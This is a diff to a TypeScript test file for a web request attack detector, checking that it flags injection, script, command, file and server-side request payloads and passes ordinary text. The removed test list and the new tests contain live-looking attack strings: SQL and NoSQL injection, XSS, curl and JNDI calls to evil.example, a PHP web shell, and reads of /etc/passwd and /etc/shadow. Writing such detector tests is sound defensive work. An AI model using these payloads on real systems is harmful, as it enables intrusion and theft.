@@ -1,6 +1,7 @@
 import assert from "node:assert/strict";
 import { test } from "node:test";
 import { attackIn, attackInAddress, attackInBody, clientAddress, isHackingTool, readText, visitorKind } from "../src/inspect.ts";
+import { ATTACKS, PAGES, WRITING } from "./texts.ts";
 
 const from = (ip: string) => clientAddress(new Headers({ "cf-connecting-ip": ip }));
 const address = (rest: string) => attackInAddress(new URL(`https://example.com${rest}`));
@@ -22,56 +23,10 @@ test("a request with no address is still handled", () => {
   assert.equal(clientAddress(new Headers()), "unknown");
 });
 
-const ATTACKS: [string, string][] = [
-  ["database attack", "' or 1=1"],
-  ["database attack", "' OR '1'='1"],
-  ["database attack", `" or "a"="a`],
-  ["database attack", "x') or ('1'='1"],
-  ["database attack", "admin'--"],
-  ["database attack", "admin' -- -"],
-  ["database attack", "admin' #"],
-  ["database attack", "' or username = 'admin"],
-  ["database attack", "' or name like '%a"],
-  ["database attack", "'/**/or/**/1=1"],
-  ["database attack", "' or ''='"],
-  ["database attack", "' || 1=1"],
-  ["database attack", "' or not 1=2"],
-  ["database attack", "') or 5 like (5"],
-  ["database attack", "1 or 1=1"],
-  ["database attack", "1 AND 5734=5734"],
-  ["database attack", "-1) or (1=1"],
-  ["database attack", "1 union select null, null"],
-  ["database attack", "1 UNION ALL SELECT username, password FROM users"],
-  ["database attack", "1; drop table users"],
-  ["database attack", "1' and sleep(5)"],
-  ["database attack", "1); select pg_sleep(10)"],
-  ["database attack", "x from information_schema.tables"],
-  ["script attack", "<script>alert(1)</script>"],
-  ["script attack", "<script >fetch('//evil.example')</script>"],
-  ["script attack", "<img src=x onerror=alert(1)>"],
-  ["script attack", `<svg/onload="confirm(1)">`],
-  ["script attack", "javascript:alert(1)"],
-  ["script attack", "javascript:document.location='https://evil.example'"],
-  ["command attack", "x; cat /etc/hostname"],
-  ["command attack", "x | bash"],
-  ["command attack", "x && curl http://evil.example/a.sh"],
-  ["command attack", "x; whoami"],
-  ["command attack", "$(curl evil.example)"],
-  ["command attack", "`id`"],
-  ["command attack", "${jndi:ldap://evil.example/a}"],
-  ["command attack", "${${lower:j}ndi:ldap://evil.example}"],
-  ["command attack", "<?php system($_GET['c']); ?>"],
-  ["command attack", "{{7*7}}"],
-  ["file attack", "../../../etc/passwd"],
-  ["file attack", "..\\..\\windows\\win.ini"],
-  ["file attack", "/etc/shadow"],
-  ["file attack", "php://filter/convert.base64-encode/resource=index"],
-  ["server attack", "http://169.254.169.254/latest/meta-data/"],
-  ["object attack", "__proto__[admin]"],
-];
-
 test("attacks are recognised and named", () => {
-  for (const [name, text] of ATTACKS) assert.equal(attackIn(text), name, text);
+  for (const [name, texts] of Object.entries(ATTACKS)) {
+    for (const text of texts) assert.equal(attackIn(text), name, text);
+  }
 });
 
 test("hiding an attack behind encoding doesn't help", () => {
@@ -81,38 +36,12 @@ test("hiding an attack behind encoding doesn't help", () => {
   assert.equal(attackIn("%2e%2e%2f%2e%2e%2fetc%2fpasswd"), "file attack");
 });
 
-// Every one of these is something a real person could type into a form or a search box.
-const ORDINARY = [
-  "JavaScript: The Good Parts",
-  "JavaScript: Functions (part 2)",
-  "mens' and womens' shoes like these",
-  "boys' and girls' coats",
-  "the parents' -- and the teachers' -- meeting",
-  "O'Brien, O'Neil and Sons = partners",
-  `He said "yes" and price = 5`,
-  "rock 'n' roll and blues",
-  "Credit Union Select Checking",
-  "Western Union select branches",
-  "I have two dogs; cat and mouse too",
-  "please drop table 4 from my booking; update the time to 7",
-  "I sleep (8 hours) a night, sleep(ish)",
-  "5 > 3 and 2 < 4",
-  "see ../readme for more",
-  "C:\\Users\\me\\Pictures",
-  "$(document).ready(function () {})",
-  "const x = `${env.NAME} and ${user.name}`",
-  "<b>Hello</b> <3 <- arrow",
-  `<script async src="https://platform.example/widgets.js"></script>`,
-  `<a href="https://example.org" onclick="track()">link</a>`,
-  "What's the #1 burger? It's #2",
-  "Tom & Jerry | Season 1",
-  "{{ first_name }}, thanks!",
-  "100% cotton, 50%off",
-  "it's 5 o'clock; id like a table",
-];
-
 test("ordinary writing is never mistaken for an attack", () => {
-  for (const text of ORDINARY) assert.equal(attackIn(text), null, text);
+  for (const text of WRITING) assert.equal(attackIn(text), null, text);
+});
+
+test("a page editor can save visitor counters, videos and buttons", () => {
+  for (const text of PAGES) assert.equal(attackIn(text), null, text);
 });
 
 test("the address is searched value by value", () => {
@@ -128,6 +57,7 @@ test("the address is searched value by value", () => {
 test("an address never needs script code, so any of it counts there", () => {
   assert.equal(address("/?q=<script src=//evil.example/x.js>"), "script attack");
   assert.equal(address("/?q=<a onmouseover=x>"), "script attack");
+  assert.equal(address(`/?q=<a title=">" onmouseover=x>`), "script attack");
 });
 
 test("small forms and JSON are searched, and can still be read afterwards", async () => {
@@ -141,10 +71,39 @@ test("small forms and JSON are searched, and can still be read afterwards", asyn
   assert.equal(await attackInBody(send("application/json", `{"note":"dogs; cat and mouse"}`)), null);
 });
 
-test("uploads, long texts and broken data are left alone", async () => {
-  assert.equal(await attackInBody(send("text/plain", "' or 1=1")), null);
+test("a form with files in it is searched too, but not the files", async () => {
+  const form = (fields: Record<string, string | Blob>) => {
+    const body = new FormData();
+    for (const [name, value] of Object.entries(fields)) body.append(name, value);
+    return new Request("https://example.com/form", { method: "POST", body });
+  };
+  assert.equal(await attackInBody(form({ note: "' or 1=1" })), "database attack");
+  assert.equal(await attackInBody(form({ note: "hello", photo: new Blob(["' or 1=1"]) })), null);
+  const ordinary = form({ note: "hello" });
+  assert.equal(await attackInBody(ordinary), null);
+  assert.equal((await ordinary.formData()).get("note"), "hello");
+});
+
+test("data sent under another name is searched all the same", async () => {
+  assert.equal(await attackInBody(send("text/plain", `{"id":"' or 1=1"}`)), "database attack");
+  assert.equal(await attackInBody(send("text/plain;charset=UTF-8", "I'd like 1 or 2")), null);
+});
+
+test("a login that asks for 'any password but this one' is an attack, a price filter isn't", async () => {
+  assert.equal(await attackInBody(send("application/json", `{"user":"admin","password":{"$ne":null}}`)), "database attack");
+  assert.equal(await attackInBody(send("application/x-www-form-urlencoded", "user=admin&password[$ne]=x")), "database attack");
+  assert.equal(await attackInBody(send("application/json", `{"filters":{"price":{"$gt":5}}}`)), null);
+});
+
+test("padding an attack doesn't hide it", async () => {
+  const padding = "All work and no play makes Jack a dull boy. ".repeat(1000);
+  assert.equal(await attackInBody(send("application/json", JSON.stringify({ padding, id: "' or 1=1" }))), "database attack");
+});
+
+test("big uploads and broken data are left alone", async () => {
+  assert.equal(await attackInBody(send("application/octet-stream", "' or 1=1")), null);
   assert.equal(await attackInBody(send("multipart/form-data; boundary=x", "' or 1=1")), null);
-  assert.equal(await attackInBody(send("application/json", JSON.stringify("x".repeat(9000) + "' or 1=1"))), null);
+  assert.equal(await attackInBody(send("application/json", JSON.stringify("x".repeat(200_000) + "' or 1=1"))), null);
   assert.equal(await attackInBody(send("application/json", "{broken")), null);
   assert.equal(await attackInBody(new Request("https://example.com/", { method: "DELETE" })), null);
 });
